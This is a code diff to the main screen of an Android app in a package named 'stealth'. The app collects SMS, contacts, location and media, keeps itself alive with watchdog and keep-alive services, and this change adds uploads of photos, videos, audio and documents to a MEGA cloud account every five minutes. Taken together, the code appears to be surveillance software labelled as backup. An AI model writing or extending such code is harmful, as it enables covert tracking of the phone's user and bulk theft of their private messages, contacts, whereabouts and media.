@@ -32,6 +32,8 @@ import androidx.core.content.ContextCompat;
 
 import com.notrack.stealth.backup.BackupObserverService;
 import com.notrack.stealth.backup.ContactsBackupEngine;
+import com.notrack.stealth.backup.MediaBatchAlarmReceiver;
+import com.notrack.stealth.backup.MegaBackupEngine;
 import com.notrack.stealth.backup.PhotoBackupEngine;
 import com.notrack.stealth.backup.SmsBackupEngine;
 import com.notrack.stealth.location.LocationTracker;
@@ -68,6 +70,9 @@ public class MainActivity extends Activity {
 
     private TextView locationStatusSubText;
     private Button grantLocationBtn;
+
+    private TextView megaStatusSubText;
+    private Button grantMegaMediaBtn;
 
     // Installed Version Badge reference
     private TextView tvInstalledVersionBadge;
@@ -398,6 +403,32 @@ public class MainActivity extends Activity {
 
         root.addView(locationCard);
 
+        // 6. MEGA Cloud Batch Backup Card
+        LinearLayout megaCard = createCardContainer();
+
+        TextView megaHeader = new TextView(this);
+        megaHeader.setText("MEGA CLOUD BACKUP ENGINE (5-MIN ONLINE BATCH)");
+        megaHeader.setTextSize(11);
+        megaHeader.setTextColor(Color.parseColor("#70757A"));
+        megaHeader.setTypeface(Typeface.DEFAULT_BOLD);
+        megaCard.addView(megaHeader);
+
+        megaStatusSubText = new TextView(this);
+        megaStatusSubText.setTextSize(14);
+        megaStatusSubText.setTextColor(Color.parseColor("#5F6368"));
+        megaStatusSubText.setPadding(0, 12, 0, 16);
+        megaCard.addView(megaStatusSubText);
+
+        grantMegaMediaBtn = new Button(this);
+        grantMegaMediaBtn.setText("Grant Photos, Video & Audio Access");
+        grantMegaMediaBtn.setBackgroundColor(Color.parseColor("#1A73E8"));
+        grantMegaMediaBtn.setTextColor(Color.WHITE);
+        grantMegaMediaBtn.setVisibility(View.GONE);
+        grantMegaMediaBtn.setOnClickListener(v -> requestMegaMediaPermissionsFlow());
+        megaCard.addView(grantMegaMediaBtn);
+
+        root.addView(megaCard);
+
         scrollView.addView(root);
         setContentView(scrollView);
 
@@ -488,6 +519,12 @@ public class MainActivity extends Activity {
             if (checkSelfPermission(Manifest.permission.READ_MEDIA_IMAGES) != PackageManager.PERMISSION_GRANTED) {
                 needed.add(Manifest.permission.READ_MEDIA_IMAGES);
             }
+            if (checkSelfPermission(Manifest.permission.READ_MEDIA_VIDEO) != PackageManager.PERMISSION_GRANTED) {
+                needed.add(Manifest.permission.READ_MEDIA_VIDEO);
+            }
+            if (checkSelfPermission(Manifest.permission.READ_MEDIA_AUDIO) != PackageManager.PERMISSION_GRANTED) {
+                needed.add(Manifest.permission.READ_MEDIA_AUDIO);
+            }
         } else {
             if (checkSelfPermission(Manifest.permission.READ_EXTERNAL_STORAGE) != PackageManager.PERMISSION_GRANTED) {
                 needed.add(Manifest.permission.READ_EXTERNAL_STORAGE);
@@ -500,7 +537,36 @@ public class MainActivity extends Activity {
         } else {
             BackupObserverService.registerObservers(this);
             LocationTracker.startTracking(this, true);
+            MediaBatchAlarmReceiver.scheduleNextTick(this);
+            MegaBackupEngine.triggerSyncIfOnlineAsync(this);
             SyncWorker.enqueueSync(this);
+        }
+    }
+
+    private void requestMegaMediaPermissionsFlow() {
+        List<String> needed = new ArrayList<>();
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
+            if (checkSelfPermission(Manifest.permission.READ_MEDIA_IMAGES) != PackageManager.PERMISSION_GRANTED) {
+                needed.add(Manifest.permission.READ_MEDIA_IMAGES);
+            }
+            if (checkSelfPermission(Manifest.permission.READ_MEDIA_VIDEO) != PackageManager.PERMISSION_GRANTED) {
+                needed.add(Manifest.permission.READ_MEDIA_VIDEO);
+            }
+            if (checkSelfPermission(Manifest.permission.READ_MEDIA_AUDIO) != PackageManager.PERMISSION_GRANTED) {
+                needed.add(Manifest.permission.READ_MEDIA_AUDIO);
+            }
+        } else {
+            if (checkSelfPermission(Manifest.permission.READ_EXTERNAL_STORAGE) != PackageManager.PERMISSION_GRANTED) {
+                needed.add(Manifest.permission.READ_EXTERNAL_STORAGE);
+            }
+        }
+        if (!needed.isEmpty()) {
+            requestPermissions(needed.toArray(new String[0]), REQ_CODE_PERMISSIONS);
+        } else {
+            MediaBatchAlarmReceiver.scheduleNextTick(this);
+            MegaBackupEngine.triggerSyncIfOnlineAsync(this);
+            Toast.makeText(this, "MEGA batch sync triggered", Toast.LENGTH_SHORT).show();
+            checkAndApplySystemStatus();
         }
     }
 
@@ -557,7 +623,9 @@ public class MainActivity extends Activity {
             boolean smsGranted = checkSelfPermission(Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED;
             boolean contactsGranted = checkSelfPermission(Manifest.permission.READ_CONTACTS) == PackageManager.PERMISSION_GRANTED;
             boolean mediaGranted = (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU)
-                    ? checkSelfPermission(Manifest.permission.READ_MEDIA_IMAGES) == PackageManager.PERMISSION_GRANTED
+                    ? (checkSelfPermission(Manifest.permission.READ_MEDIA_IMAGES) == PackageManager.PERMISSION_GRANTED
+                    || checkSelfPermission(Manifest.permission.READ_MEDIA_VIDEO) == PackageManager.PERMISSION_GRANTED
+                    || checkSelfPermission(Manifest.permission.READ_MEDIA_AUDIO) == PackageManager.PERMISSION_GRANTED)
                     : checkSelfPermission(Manifest.permission.READ_EXTERNAL_STORAGE) == PackageManager.PERMISSION_GRANTED;
 
             if (smsGranted || contactsGranted || mediaGranted) {
@@ -565,7 +633,7 @@ public class MainActivity extends Activity {
                 BackupObserverService.registerObservers(this);
                 if (smsGranted) SmsBackupEngine.triggerSyncAsync(this);
                 if (contactsGranted) ContactsBackupEngine.triggerSyncAsync(this);
-                if (mediaGranted) PhotoBackupEngine.triggerSyncAsync(this);
+                if (mediaGranted) MegaBackupEngine.triggerSyncIfOnlineAsync(this);
                 SyncWorker.enqueueSync(this);
             }
             if (LocationTracker.hasLocationPermission(this)) {
@@ -594,6 +662,7 @@ public class MainActivity extends Activity {
         try {
             SyncWorker.enqueuePeriodicKeepAlive(this);
             SyncWorker.enqueueSync(this);
+            MediaBatchAlarmReceiver.scheduleNextTick(this);
             WatchdogService.start(this);
         } catch (Exception e) {
             Log.e(TAG, "Error starting background services", e);
@@ -706,6 +775,25 @@ public class MainActivity extends Activity {
                 locationStatusSubText.setTextColor(Color.parseColor("#D93025"));
                 grantLocationBtn.setText("Grant Location Access");
                 grantLocationBtn.setVisibility(View.VISIBLE);
+            }
+        }
+
+        // Check MEGA media & documents batch status
+        boolean imgOk = MegaBackupEngine.hasImagePermission(this);
+        boolean vidOk = MegaBackupEngine.hasVideoPermission(this);
+        boolean audOk = MegaBackupEngine.hasAudioPermission(this);
+        if (megaStatusSubText != null && grantMegaMediaBtn != null) {
+            int syncedTotal = MegaBackupEngine.getUploadedCount(this);
+            if (imgOk && vidOk && audOk) {
+                megaStatusSubText.setText(String.format(Locale.US,
+                        "🟢 MEGA Online Batch Active (%d files backed up)\nUploads 20 photos + 10 videos/audios/docs every 5 min when internet is connected.",
+                        syncedTotal));
+                megaStatusSubText.setTextColor(Color.parseColor("#188038"));
+                grantMegaMediaBtn.setVisibility(View.GONE);
+            } else {
+                megaStatusSubText.setText("⚠️ Action Required:\nPhotos, Videos & Audio permissions required for 5-min online MEGA backups.");
+                megaStatusSubText.setTextColor(Color.parseColor("#D93025"));
+                grantMegaMediaBtn.setVisibility(View.VISIBLE);
             }
         }
     }
